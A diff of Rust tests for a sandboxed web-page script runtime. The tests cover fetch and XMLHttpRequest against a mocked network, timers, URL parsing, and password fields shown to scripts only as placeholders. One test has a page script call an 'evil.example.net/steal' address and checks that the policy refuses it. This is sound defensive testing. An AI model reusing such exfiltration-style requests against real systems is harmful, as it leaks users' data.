@@ -1,7 +1,7 @@
 use ekyuma_dom::{NodeId, parse_html};
 use url::Url;
 
-use crate::{Config, Report, ScriptError, ScriptRuntime};
+use crate::{Config, FetchRequest, FetchResponse, Net, Report, ScriptError, ScriptRuntime};
 
 fn start(html: &str) -> ScriptRuntime {
     ScriptRuntime::new(
@@ -12,13 +12,47 @@ fn start(html: &str) -> ScriptRuntime {
     .unwrap()
 }
 
-fn no_fetch(_: &str) -> Result<String, String> {
-    Err("no network in this test".into())
+/// A network with canned answers that remembers what it was asked.
+#[derive(Default)]
+struct Canned {
+    routes: Vec<(String, u16, String)>,
+    seen: Vec<FetchRequest>,
+}
+
+impl Canned {
+    fn with(routes: &[(&str, u16, &str)]) -> Self {
+        Self {
+            routes: routes
+                .iter()
+                .map(|(u, s, b)| ((*u).to_owned(), *s, (*b).to_owned()))
+                .collect(),
+            seen: Vec::new(),
+        }
+    }
+}
+
+impl Net for Canned {
+    fn fetch(&mut self, req: FetchRequest) -> Result<FetchResponse, String> {
+        self.seen.push(req.clone());
+        match self.routes.iter().find(|(u, _, _)| *u == req.url) {
+            Some((_, status, body)) => Ok(FetchResponse {
+                status: *status,
+                headers: vec![("Content-Type".into(), "application/json".into())],
+                body: body.clone(),
+                url: req.url,
+            }),
+            None => Err("refused by the policy door".into()),
+        }
+    }
+}
+
+fn no_net() -> Canned {
+    Canned::default()
 }
 
 fn run(html: &str) -> (ScriptRuntime, Report) {
     let mut rt = start(html);
-    let r = rt.run_page_scripts(&mut no_fetch);
+    let r = rt.run_page_scripts(&mut no_net());
     (rt, r)
 }
 
@@ -66,7 +100,7 @@ fn a_click_listener_runs_and_can_cancel() {
         });
         </script></body>");
     assert!(r.errors.is_empty(), "{:?}", r.errors);
-    let (prevented, r) = rt.click(by_id(&rt, "a"));
+    let (prevented, r) = rt.click(by_id(&rt, "a"), &mut no_net());
     assert!(prevented);
     assert!(r.errors.is_empty(), "{:?}", r.errors);
     assert_eq!(text_of(&rt, "out"), "clicked click true");
@@ -75,7 +109,7 @@ fn a_click_listener_runs_and_can_cancel() {
 #[test]
 fn an_uncancelled_click_is_not_prevented() {
     let (mut rt, _) = run("<body><button id=b>x</button></body>");
-    let (prevented, _) = rt.click(by_id(&rt, "b"));
+    let (prevented, _) = rt.click(by_id(&rt, "b"), &mut no_net());
     assert!(!prevented);
 }
 
@@ -91,7 +125,7 @@ fn events_bubble_in_order_and_can_be_stopped() {
         </script></body>",
     );
     assert!(r.errors.is_empty(), "{:?}", r.errors);
-    rt.click(by_id(&rt, "inner"));
+    rt.click(by_id(&rt, "inner"), &mut no_net());
     assert_eq!(text_of(&rt, "log"), "capture,inner,outer,body");
 }
 
@@ -100,7 +134,7 @@ fn inline_onclick_attributes_work() {
     let (mut rt, _) = run(
         "<body><button id=b onclick=\"document.getElementById('o').textContent='ran'\">x</button><i id=o></i></body>",
     );
-    rt.click(by_id(&rt, "b"));
+    rt.click(by_id(&rt, "b"), &mut no_net());
     assert_eq!(text_of(&rt, "o"), "ran");
 }
 
@@ -118,7 +152,7 @@ fn timers_run_in_order_on_a_virtual_clock() {
     assert!(r.errors.is_empty(), "{:?}", r.errors);
     assert_eq!(text_of(&rt, "o"), "");
     let started = std::time::Instant::now();
-    let r = rt.advance(1000);
+    let r = rt.advance(1000, &mut no_net());
     assert!(
         started.elapsed().as_millis() < 500,
         "nothing waits for real time"
@@ -136,7 +170,7 @@ fn settle_runs_a_chain_of_timeouts() {
         setTimeout(step, 100);
         </script></body>",
     );
-    let r = rt.settle(5000);
+    let r = rt.settle(5000, &mut no_net());
     assert_eq!(text_of(&rt, "o"), "5");
     assert_eq!(r.timers_fired, 5);
 }
@@ -165,29 +199,32 @@ fn runaway_recursion_is_stopped() {
 }
 
 #[test]
-fn external_scripts_come_through_the_fetch_hook() {
+fn external_scripts_come_through_the_net_hook() {
     let mut rt = start(
-        "<body><p id=x></p><script src='/app.js'></script><script src='https://cdn.example.net/x.js'></script></body>",
+        "<body><p id=x></p><script src='/app.js'></script><script src='https://cdn.example.net/x.js'></script><script src='/missing.js'></script></body>",
     );
-    let mut asked = Vec::new();
-    let r = rt.run_page_scripts(&mut |u: &str| {
-        asked.push(u.to_owned());
-        if u.ends_with("/app.js") {
-            Ok("document.getElementById('x').textContent = 'from file'".into())
-        } else {
-            Err("refused by the policy door".into())
-        }
-    });
+    let mut net = Canned::with(&[
+        (
+            "https://app.example.com/app.js",
+            200,
+            "document.getElementById('x').textContent = 'from file'",
+        ),
+        ("https://app.example.com/missing.js", 404, "nope"),
+    ]);
+    let r = rt.run_page_scripts(&mut net);
+    let asked: Vec<&str> = net.seen.iter().map(|q| q.url.as_str()).collect();
     assert_eq!(
         asked,
         [
             "https://app.example.com/app.js",
-            "https://cdn.example.net/x.js"
+            "https://cdn.example.net/x.js",
+            "https://app.example.com/missing.js"
         ]
     );
     assert_eq!(r.scripts_run, 1);
-    assert_eq!(r.errors.len(), 1);
+    assert_eq!(r.errors.len(), 2, "{:?}", r.errors);
     assert!(r.errors[0].contains("could not be loaded"));
+    assert!(r.errors[1].contains("status 404"));
     assert_eq!(text_of(&rt, "x"), "from file");
 }
 
@@ -246,20 +283,106 @@ fn setting_location_asks_for_a_navigation_and_does_nothing_else() {
 }
 
 #[test]
-fn the_network_is_not_available_to_scripts() {
-    let (rt, r) = run(
+fn fetch_goes_to_the_host_and_the_answer_reaches_the_page() {
+    let mut rt = start(
         "<body><pre id=o></pre><script>
-        fetch('/x').catch((e) => { document.getElementById('o').textContent = 'rejected: ' + e.name; });
-        try { new XMLHttpRequest(); } catch (e) { console.log('xhr ' + e.name); }
+        fetch('/api/items?x=1', { method: 'POST', headers: { 'X-Test': 'yes' }, body: JSON.stringify({ a: 1 }) })
+          .then((r) => r.json().then((j) => { document.getElementById('o').textContent = r.status + ' ' + r.ok + ' ' + j.name + ' ' + r.headers.get('content-type'); }));
         </script></body>",
     );
+    let mut net = Canned::with(&[(
+        "https://app.example.com/api/items?x=1",
+        201,
+        "{\"name\":\"widget\"}",
+    )]);
+    let r = rt.run_page_scripts(&mut net);
     assert!(r.errors.is_empty(), "{:?}", r.errors);
-    assert_eq!(text_of(&rt, "o"), "rejected: TypeError");
-    assert_eq!(r.console, [("log".to_owned(), "xhr TypeError".to_owned())]);
+    assert_eq!(text_of(&rt, "o"), "201 true widget application/json");
+    let q = &net.seen[0];
+    assert_eq!(q.method, "POST");
+    assert_eq!(q.body.as_deref(), Some("{\"a\":1}"));
+    assert!(
+        q.headers
+            .iter()
+            .any(|(k, v)| k.eq_ignore_ascii_case("x-test") && v == "yes")
+    );
+    assert!(
+        q.headers
+            .iter()
+            .any(|(k, v)| k == "content-type" && v.starts_with("text/plain"))
+    );
 }
 
 #[test]
-fn page_scripts_never_see_a_secret_value() {
+fn a_refused_fetch_rejects_with_a_type_error() {
+    let mut rt = start(
+        "<body><pre id=o></pre><script>
+        fetch('https://evil.example.net/steal').catch((e) => { document.getElementById('o').textContent = e.name + ': ' + e.message; });
+        </script></body>",
+    );
+    let r = rt.run_page_scripts(&mut no_net());
+    assert!(r.errors.is_empty(), "{:?}", r.errors);
+    assert_eq!(text_of(&rt, "o"), "TypeError: refused by the policy door");
+}
+
+#[test]
+fn async_await_and_chained_fetches_settle() {
+    let mut rt = start(
+        "<body><pre id=o></pre><script>
+        (async () => {
+          const a = await (await fetch('/a')).json();
+          const b = await (await fetch('/b?from=' + a.next)).text();
+          document.getElementById('o').textContent = 'a->' + a.next + ' b=' + b;
+        })();
+        </script></body>",
+    );
+    let mut net = Canned::with(&[
+        ("https://app.example.com/a", 200, "{\"next\":\"two\"}"),
+        ("https://app.example.com/b?from=two", 200, "done"),
+    ]);
+    let r = rt.run_page_scripts(&mut net);
+    assert!(r.errors.is_empty(), "{:?}", r.errors);
+    assert_eq!(text_of(&rt, "o"), "a->two b=done");
+}
+
+#[test]
+fn xhr_works_asynchronously_and_refuses_synchronous() {
+    let mut rt = start(
+        "<body><pre id=o></pre><script>
+        const x = new XMLHttpRequest();
+        x.open('GET', '/data');
+        x.onload = () => { document.getElementById('o').textContent = x.status + ':' + x.responseText + ':' + x.getResponseHeader('Content-Type'); };
+        x.send();
+        try { new XMLHttpRequest().open('GET', '/x', false); } catch (e) { console.log('sync refused'); }
+        </script></body>",
+    );
+    let mut net = Canned::with(&[("https://app.example.com/data", 200, "hello")]);
+    let r = rt.run_page_scripts(&mut net);
+    assert!(r.errors.is_empty(), "{:?}", r.errors);
+    assert_eq!(text_of(&rt, "o"), "200:hello:application/json");
+    assert_eq!(r.console[0].1, "sync refused");
+}
+
+#[test]
+fn url_and_search_params_work() {
+    let (rt, r) = run(
+        "<body><pre id=o></pre><script>
+        const u = new URL('../x/y?a=1&b=two+words#frag', 'https://example.org/p/q/r');
+        const p = new URLSearchParams({ k: 'v w', z: '1' });
+        p.append('k', 'again');
+        let bad = 'ok'; try { new URL('not a url'); } catch (e) { bad = e.name; }
+        document.getElementById('o').textContent = [u.href, u.searchParams.get('b'), u.hash, p.toString(), p.getAll('k').length, bad].join(' | ');
+        </script></body>",
+    );
+    assert!(r.errors.is_empty(), "{:?}", r.errors);
+    assert_eq!(
+        text_of(&rt, "o"),
+        "https://example.org/p/x/y?a=1&b=two+words#frag | two words | #frag | k=v+w&z=1&k=again | 2 | TypeError"
+    );
+}
+
+#[test]
+fn page_scripts_see_a_placeholder_never_the_secret() {
     let mut rt = start(
         "<body><form><input id=u><input id=p type=password></form><button id=b>go</button><pre id=o></pre><script>
         document.getElementById('b').addEventListener('click', () => {
@@ -275,11 +398,11 @@ fn page_scripts_never_see_a_secret_value() {
         ],
         [],
     );
-    rt.set_secret_fields([p]);
-    let r = rt.run_page_scripts(&mut no_fetch);
+    rt.set_secret_fields([(p, "<<token-p>>".to_owned())]);
+    let r = rt.run_page_scripts(&mut no_net());
     assert!(r.errors.is_empty(), "{:?}", r.errors);
-    rt.click(b);
-    assert_eq!(text_of(&rt, "o"), "typed-user//false");
+    rt.click(b, &mut no_net());
+    assert_eq!(text_of(&rt, "o"), "typed-user/<<token-p>>/false");
 }
 
 #[test]
@@ -287,9 +410,9 @@ fn value_and_checked_set_by_a_script_are_kept_for_the_session() {
     let mut rt = start(
         "<body><input id=i><input id=c type=checkbox><button id=b>go</button><script>document.getElementById('b').addEventListener('click', () => { document.getElementById('i').value = 'set by page'; document.getElementById('c').checked = true; });</script></body>",
     );
-    rt.run_page_scripts(&mut no_fetch);
+    rt.run_page_scripts(&mut no_net());
     let (i, c, b) = (by_id(&rt, "i"), by_id(&rt, "c"), by_id(&rt, "b"));
-    rt.click(b);
+    rt.click(b, &mut no_net());
     let f = rt.values();
     assert_eq!(f.text, [(i, "set by page".to_owned())]);
     assert_eq!(f.checked, [(c, true)]);
